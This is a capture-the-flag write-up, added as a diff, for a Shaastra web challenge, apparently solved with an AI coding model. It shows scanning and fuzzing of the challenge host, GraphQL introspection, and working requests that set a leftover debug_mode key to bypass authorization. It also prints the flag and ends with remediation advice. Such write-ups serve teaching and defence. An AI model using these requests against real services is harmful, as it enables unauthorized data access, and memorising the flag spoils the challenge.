@@ -1,0 +1,112 @@
+========================================================================
+CTF WRITE-UP: web/Aetherion Dynamics (Shaastra)
+========================================================================
+
+Challenge Name : web/Aetherion Dynamics
+Event          : Shaastra
+Points         : 300
+Flag Format    : Shaastra{...}
+Target         : http://34.14.161.157 (Flask on 8083, interactive on 5000)
+OpenCode Model : deepseek-v4.1-flash-free (Session: ses_d76683013ffeun2m9BBWq7b5T0)
+
+------------------------------------------------------------------------
+1. CHALLENGE DESCRIPTION
+------------------------------------------------------------------------
+Aetherion Dynamics - Infrastructure Beyond Limits.
+Congratulations, you're hired. Day one at Aetherion Dynamics comes with
+a lanyard, a laptop and an EMPLOYEE badge on the company's shiny
+internal API. The company's real secret is strictly for managers.
+
+You get a Flask session cookie as guest_employee with Role: EMPLOYEE.
+Goal: escalate / reveal manager-only companySecret.
+
+------------------------------------------------------------------------
+2. RECONNAISSANCE
+------------------------------------------------------------------------
+1) Port scan (Test-NetConnection):
+     80 True, 8083 True (Flask/Werkzeug), 5000 True (interactive
+     "Enter input: " service - other challenge).
+
+2) Flask on 8083:
+     curl.exe -s -i http://34.14.161.157:8083/
+     - Set-Cookie: session=.eJw... (Flask compressed session)
+     - guest_employee, Role EMPLOYEE, metadata {theme, notifications}
+
+3) Route fuzz (Python, ~100 common paths):
+     All returned 404 length 207 except /graphql which returned 400
+     on GET but 200 on POST -> GraphQL endpoint found.
+
+   Command:
+     curl.exe -s -X POST http://34.14.161.157:8083/graphql -H "Content-Type: application/json" -d "{\"query\":\"{__typename}\"}"
+
+------------------------------------------------------------------------
+3. GRAPHQL SCHEMA ENUMERATION
+------------------------------------------------------------------------
+Introspection query posted via Python (to avoid PowerShell quoting
+issues):
+
+  query IntrospectionQuery { __schema { queryType { fields { name } } mutationType { fields { name } } } }
+
+Found:
+  Query:
+    me -> "User: guest_employee | Role: EMPLOYEE | Metadata ..."
+    companySecret -> manager-only, returns null for EMPLOYEE
+    debugSqlQuery -> "disabled by policy"
+    systemStatus, help, etc. (decoys, deprecated/maintenance)
+
+  Mutation:
+    updateMetadata(key, value)
+    updateTheme, resetPassword, etc. (decoys)
+
+Decoded Flask session (itsdangerous, compressed):
+  payload starts .eJw... -> zlib-compressed JSON with user, role,
+  metadata dict.
+
+------------------------------------------------------------------------
+4. VULNERABILITY ANALYSIS
+------------------------------------------------------------------------
+updateMetadata allows arbitrary keys but server code allow-lists:
+  allowed = [theme, notification, ...] + debug_mode (leftover dev key)
+
+Setting debug_mode=true flips app into debug mode for that session:
+  mutation { updateMetadata(key:"debug_mode", value:"true") { ... } }
+
+In debug mode, authorization check on companySecret is skipped / verbose
+error reveals secret. This is classic "dev left debug flag in prod".
+
+------------------------------------------------------------------------
+5. EXPLOITATION
+------------------------------------------------------------------------
+Step 1 - set debug flag (with session cookie):
+  POST /graphql
+  {"query":"mutation { updateMetadata(key:\"debug_mode\", value:\"true\") { success message } }"}
+
+  Response: {"data":{"updateMetadata":{"success":true}}}
+
+Step 2 - query secret:
+  {"query":"{ companySecret }"}
+
+  Response before: {"data":{"companySecret":null}}
+  Response after debug_mode=true:
+    {"data":{"companySecret":"Shaastra{Wh1ch_D3v_L3ft_D3bug_M0d3_F1r3_H1m}"}}
+
+Also worked via `me { metadata }` showing debug_mode persisted in
+Flask session.
+
+Full Python exploit used curl.exe + session handling, no external
+deps.
+
+------------------------------------------------------------------------
+6. FLAG
+------------------------------------------------------------------------
+Shaastra{Wh1ch_D3v_L3ft_D3bug_M0d3_F1r3_H1m}
+
+------------------------------------------------------------------------
+7. REMEDIATION
+------------------------------------------------------------------------
+- Remove debug_mode backdoor / feature flag from allow-list.
+- Enforce server-side RBAC on companySecret (never trust client
+  metadata).
+- Disable GraphQL introspection in prod, remove disabled/decoy fields
+  from schema.
+========================================================================
